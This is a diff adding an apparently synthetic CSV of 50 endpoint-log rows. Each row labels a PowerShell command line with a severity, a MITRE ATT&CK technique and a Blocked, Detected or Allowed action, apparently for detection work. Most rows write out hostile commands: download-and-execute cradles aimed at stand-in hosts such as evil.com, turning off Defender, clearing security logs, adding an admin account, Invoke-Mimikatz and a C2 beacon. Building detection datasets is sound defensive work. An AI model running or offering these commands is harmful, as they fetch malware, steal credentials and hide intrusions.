@@ -1,0 +1,51 @@
+time,hostname,username,parent_process,process_name,command_line,script_name,event_type,severity,source_ip,destination_ip,destination_port,action,mitre_technique
+2026-07-05 09:00:11,WIN-001,alice,explorer.exe,powershell.exe,"powershell.exe -NoProfile -ExecutionPolicy Bypass -EncodedCommand SQBFAFgA",encoded_command.ps1,Encoded PowerShell,Critical,10.0.0.5,185.244.25.33,443,Blocked,T1059.001
+2026-07-05 09:02:34,WIN-002,bob,winword.exe,powershell.exe,"powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -File invoice.ps1",invoice.ps1,Hidden Window,High,10.0.0.6,91.219.236.120,80,Blocked,T1059.001
+2026-07-05 09:05:12,WIN-003,charlie,excel.exe,powershell.exe,"powershell.exe IEX(New-Object Net.WebClient).DownloadString('http://malicious-site.com/payload.ps1')",payload.ps1,Download Cradle,Critical,10.0.0.7,45.155.205.233,80,Blocked,T1105
+2026-07-05 09:08:45,WIN-004,david,outlook.exe,powershell.exe,"powershell.exe Invoke-WebRequest http://bad-domain.net/dropper.exe",dropper.ps1,Invoke-WebRequest,High,10.0.0.8,193.32.162.90,80,Blocked,T1105
+2026-07-05 09:11:29,WIN-005,emma,cmd.exe,powershell.exe,"powershell.exe -nop -w hidden -c IEX(New-Object Net.WebClient).DownloadString('http://evil-ip.net/a.ps1')",download.ps1,Suspicious Execution,Critical,10.0.0.9,104.248.22.10,443,Blocked,T1027
+2026-07-05 09:14:03,WIN-006,frank,explorer.exe,powershell.exe,"powershell.exe Get-Process",none,Benign Command,Low,10.0.0.10,0.0.0.0,0,Allowed,T1059.001
+2026-07-05 09:17:21,WIN-007,grace,wmiprvse.exe,powershell.exe,"powershell.exe Start-Process calc.exe",none,Suspicious Parent,Medium,10.0.0.11,0.0.0.0,0,Detected,T1047
+2026-07-05 09:20:54,WIN-008,henry,mshta.exe,powershell.exe,"powershell.exe -EncodedCommand JAB3AGMAPQBOAGUAdwA=",encoded.ps1,Encoded PowerShell,Critical,10.0.0.12,198.54.117.12,443,Blocked,T1059.001
+2026-07-05 09:23:30,WIN-009,irene,chrome.exe,powershell.exe,"powershell.exe Invoke-Expression (New-Object Net.WebClient).DownloadString('http://phish-login.co/update.ps1')",update.ps1,IEX Download,Critical,10.0.0.13,203.0.113.56,80,Blocked,T1105
+2026-07-05 09:26:11,WIN-010,jack,taskeng.exe,powershell.exe,"powershell.exe -File maintenance.ps1",maintenance.ps1,Scheduled Task,Medium,10.0.0.14,0.0.0.0,0,Detected,T1053
+2026-07-05 09:29:47,WIN-011,kate,services.exe,powershell.exe,"powershell.exe Set-MpPreference -DisableRealtimeMonitoring $true",defender.ps1,Defense Evasion,Critical,10.0.0.15,0.0.0.0,0,Blocked,T1562.001
+2026-07-05 09:32:05,WIN-012,lucas,explorer.exe,powershell.exe,"powershell.exe Get-ChildItem C:\Users",none,Benign Command,Low,10.0.0.16,0.0.0.0,0,Allowed,T1059.001
+2026-07-05 09:35:28,WIN-013,mia,winword.exe,powershell.exe,"powershell.exe DownloadFile('http://evil.com/p.exe')",download.ps1,Download Cradle,Critical,10.0.0.17,203.0.113.77,80,Blocked,T1105
+2026-07-05 09:38:52,WIN-014,noah,excel.exe,powershell.exe,"powershell.exe -EncodedCommand UwB0AGEAcgB0",encoded2.ps1,Encoded PowerShell,High,10.0.0.18,185.199.108.1,443,Blocked,T1027
+2026-07-05 09:41:19,WIN-015,olivia,powershell.exe,powershell.exe,"powershell.exe Invoke-Mimikatz",mimikatz.ps1,Credential Access,Critical,10.0.0.19,0.0.0.0,0,Blocked,T1003
+2026-07-05 09:44:44,WIN-016,peter,rundll32.exe,powershell.exe,"powershell.exe loader.ps1",loader.ps1,Suspicious Parent,High,10.0.0.20,192.168.50.5,8080,Detected,T1218.011
+2026-07-05 09:47:10,WIN-017,queen,explorer.exe,powershell.exe,"powershell.exe Test-NetConnection 8.8.8.8",none,Network Test,Low,10.0.0.21,8.8.8.8,53,Allowed,T1046
+2026-07-05 09:50:35,WIN-018,ryan,outlook.exe,powershell.exe,"powershell.exe Start-BitsTransfer http://malware.net/file.exe",bits.ps1,BITS Download,High,10.0.0.22,185.244.25.44,443,Blocked,T1197
+2026-07-05 09:53:08,WIN-019,sophia,wmiprvse.exe,powershell.exe,"powershell.exe whoami;hostname",discovery.ps1,Discovery,Medium,10.0.0.23,0.0.0.0,0,Detected,T1082
+2026-07-05 09:56:59,WIN-020,thomas,cmd.exe,powershell.exe,"powershell.exe Add-MpPreference -ExclusionPath C:\Users\Public",exclusion.ps1,Defense Evasion,Critical,10.0.0.24,0.0.0.0,0,Blocked,T1562.001
+2026-07-05 10:00:13,WIN-021,uma,chrome.exe,powershell.exe,"powershell.exe iwr http://payload.net/shell.ps1 | iex",shell.ps1,Download Cradle,Critical,10.0.0.25,192.0.2.44,80,Blocked,T1105
+2026-07-05 10:03:40,WIN-022,victor,explorer.exe,powershell.exe,"powershell.exe Get-Service",none,Benign Command,Low,10.0.0.26,0.0.0.0,0,Allowed,T1059.001
+2026-07-05 10:06:25,WIN-023,will,winword.exe,powershell.exe,"powershell.exe -EncodedCommand aQBlAHgA",encoded3.ps1,Encoded PowerShell,Critical,10.0.0.27,198.18.0.22,80,Blocked,T1027
+2026-07-05 10:09:55,WIN-024,xavier,mshta.exe,powershell.exe,"powershell.exe New-Object System.Net.WebClient",webclient.ps1,Suspicious Execution,High,10.0.0.28,185.199.108.9,8080,Detected,T1105
+2026-07-05 10:12:31,WIN-025,yara,taskhostw.exe,powershell.exe,"powershell.exe startup.ps1",startup.ps1,Persistence,High,10.0.0.29,0.0.0.0,0,Detected,T1547.001
+2026-07-05 10:15:06,WIN-026,zack,explorer.exe,powershell.exe,"powershell.exe Compress-Archive C:\Users\zack\Documents C:\Temp\data.zip",archive.ps1,Collection,Medium,10.0.0.30,0.0.0.0,0,Detected,T1560
+2026-07-05 10:18:23,WIN-027,alice,powershell.exe,powershell.exe,"powershell.exe Invoke-WebRequest http://c2-server.org/beacon -Method POST",beacon.ps1,C2 Communication,Critical,10.0.0.31,203.0.113.33,443,Blocked,T1071
+2026-07-05 10:21:48,WIN-028,bob,cmd.exe,powershell.exe,"powershell.exe -NoP -W Hidden -C Start-Process powershell -ArgumentList '-enc SQBFAFgA'",spawn.ps1,Process Spawn,High,10.0.0.32,198.51.100.88,443,Blocked,T1059.001
+2026-07-05 10:24:17,WIN-029,charlie,explorer.exe,powershell.exe,"powershell.exe Get-EventLog Security -Newest 10",none,Log Review,Low,10.0.0.33,0.0.0.0,0,Allowed,T1059.001
+2026-07-05 10:27:42,WIN-030,david,outlook.exe,powershell.exe,"powershell.exe iex(iwr http://185.244.25.60/stage.ps1)",stage.ps1,IEX Download,Critical,10.0.0.34,185.244.25.60,80,Blocked,T1105
+2026-07-05 10:30:15,WIN-031,emma,excel.exe,powershell.exe,"powershell.exe -WindowStyle Hidden -File macro_payload.ps1",macro_payload.ps1,Hidden Window,High,10.0.0.35,203.0.113.150,445,Detected,T1059.001
+2026-07-05 10:33:51,WIN-032,frank,services.exe,powershell.exe,"powershell.exe New-ItemProperty HKCU:\Software\Microsoft\Windows\CurrentVersion\Run",persist.ps1,Persistence,High,10.0.0.36,0.0.0.0,0,Detected,T1547.001
+2026-07-05 10:36:37,WIN-033,grace,wmiprvse.exe,powershell.exe,"powershell.exe Invoke-Command -ComputerName WIN-045",remote.ps1,Remote Execution,High,10.0.0.37,10.0.0.45,5985,Detected,T1021.006
+2026-07-05 10:39:20,WIN-034,henry,explorer.exe,powershell.exe,"powershell.exe Get-ChildItem C:\Windows\Temp",none,Benign Command,Low,10.0.0.38,0.0.0.0,0,Allowed,T1059.001
+2026-07-05 10:42:08,WIN-035,irene,winword.exe,powershell.exe,"powershell.exe -EncodedCommand JABjAD0ATgBlAHcA",encoded4.ps1,Encoded PowerShell,Critical,10.0.0.39,203.0.113.201,80,Blocked,T1027
+2026-07-05 10:45:44,WIN-036,jack,cmd.exe,powershell.exe,"powershell.exe Start-Process C:\Users\Public\payload.exe",payload_launcher.ps1,Payload Execution,High,10.0.0.40,0.0.0.0,0,Blocked,T1204
+2026-07-05 10:48:19,WIN-037,kate,powershell.exe,powershell.exe,"powershell.exe net user support P@ssw0rd /add",useradd.ps1,Account Creation,High,10.0.0.41,0.0.0.0,0,Detected,T1136
+2026-07-05 10:51:33,WIN-038,lucas,powershell.exe,powershell.exe,"powershell.exe net localgroup administrators support /add",adminadd.ps1,Privilege Escalation,Critical,10.0.0.42,0.0.0.0,0,Blocked,T1068
+2026-07-05 10:54:26,WIN-039,mia,chrome.exe,powershell.exe,"powershell.exe curl http://malicious-download.net/tool.exe",curl_download.ps1,Download Cradle,High,10.0.0.43,198.51.100.99,80,Blocked,T1105
+2026-07-05 10:57:50,WIN-040,noah,explorer.exe,powershell.exe,"powershell.exe Get-LocalUser",none,Discovery,Medium,10.0.0.44,0.0.0.0,0,Detected,T1087
+2026-07-05 11:00:12,WIN-041,olivia,rundll32.exe,powershell.exe,"powershell.exe iwr http://badhost.net/loader.ps1 | iex",loader.ps1,Download Cradle,Critical,10.0.0.45,203.0.113.250,8080,Blocked,T1105
+2026-07-05 11:03:39,WIN-042,peter,outlook.exe,powershell.exe,"powershell.exe invoice.ps1",invoice.ps1,Suspicious Execution,High,10.0.0.46,0.0.0.0,0,Detected,T1204
+2026-07-05 11:06:04,WIN-043,queen,powershell.exe,powershell.exe,"powershell.exe Clear-EventLog -LogName Security",clear_logs.ps1,Defense Evasion,Critical,10.0.0.47,0.0.0.0,0,Blocked,T1070.001
+2026-07-05 11:09:27,WIN-044,ryan,cmd.exe,powershell.exe,"powershell.exe wevtutil cl Security",wevtutil_clear.ps1,Log Clearing,Critical,10.0.0.48,0.0.0.0,0,Blocked,T1070.001
+2026-07-05 11:12:43,WIN-045,sophia,taskeng.exe,powershell.exe,"powershell.exe -ExecutionPolicy Bypass -File daily_task.ps1",daily_task.ps1,Scheduled Task,Medium,10.0.0.49,0.0.0.0,0,Detected,T1053
+2026-07-05 11:15:21,WIN-046,thomas,excel.exe,powershell.exe,"powershell.exe iex(iwr http://evil.com/x.ps1)",x.ps1,IEX Download,Critical,10.0.0.50,185.244.25.99,80,Blocked,T1105
+2026-07-05 11:18:38,WIN-047,uma,explorer.exe,powershell.exe,"powershell.exe Get-NetTCPConnection",none,Network Discovery,Low,10.0.0.51,0.0.0.0,0,Allowed,T1049
+2026-07-05 11:21:02,WIN-048,victor,winword.exe,powershell.exe,"powershell.exe -EncodedCommand UwB0AGEAcgB0AC0AUAByAG8AYwBlAHMAcwA=",macro_encoded.ps1,Encoded PowerShell,Critical,10.0.0.52,203.0.113.202,443,Blocked,T1027
+2026-07-05 11:24:31,WIN-049,will,mshta.exe,powershell.exe,"powershell.exe Invoke-WebRequest http://payload-cdn.net/run.ps1",run.ps1,Invoke-WebRequest,High,10.0.0.53,192.0.2.88,80,Blocked,T1105
+2026-07-05 11:27:56,WIN-050,xavier,powershell.exe,powershell.exe,"powershell.exe Get-ComputerInfo",none,Benign Command,Low,10.0.0.54,0.0.0.0,0,Allowed,T1082
